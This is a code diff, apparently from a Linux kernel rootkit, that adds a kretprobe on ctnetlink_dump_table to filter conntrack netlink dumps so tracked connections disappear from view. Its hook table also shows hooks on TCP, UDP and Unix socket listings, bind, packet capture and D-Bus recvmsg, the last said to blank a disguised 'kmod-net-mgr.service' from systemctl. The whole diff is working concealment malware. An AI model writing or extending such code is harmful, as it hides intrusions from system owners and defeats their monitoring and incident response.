@@ -1296,6 +1296,41 @@ drop:
     return NCH_HIDE_CUSTOM;
 }
 
+/* P6 phase 9: ctnetlink_dump_table on the kprobe backend. The ftrace
+ * tier post-filters the skb the dump built; a kretprobe pair does the
+ * same: entry saves skb (regs->di), the ret handler filters skb->data
+ * over the returned length and skb_trims when anything was removed.
+ * filter_conntrack_messages is non-sleeping (memcmp/memmove only) so
+ * it is safe in the kretprobe trampoline context. regs->ax keeps the
+ * original return — netlink consumes skb->len, which the trim fixed. */
+struct ctnl_kret_data {
+    struct sk_buff *skb;
+};
+
+static int ctnetlink_dump_entry(struct kretprobe_instance *ri,
+                                 struct pt_regs *regs)
+{
+    struct ctnl_kret_data *d = (struct ctnl_kret_data *)ri->data;
+
+    d->skb = (struct sk_buff *)regs->di;
+    return 0;
+}
+
+static int ctnetlink_dump_ret(struct kretprobe_instance *ri,
+                               struct pt_regs *regs)
+{
+    struct ctnl_kret_data *d = (struct ctnl_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+    long new_len;
+
+    if (ret > 0 && d->skb && d->skb->data) {
+        new_len = filter_conntrack_messages(d->skb->data, ret);
+        if (new_len > 0 && new_len < ret)
+            skb_trim(d->skb, (unsigned int)new_len);
+    }
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
@@ -1304,6 +1339,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
+    KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
+               sizeof(struct ctnl_kret_data)),
     /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
     KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
                sizeof(struct dbus_kret_data)),
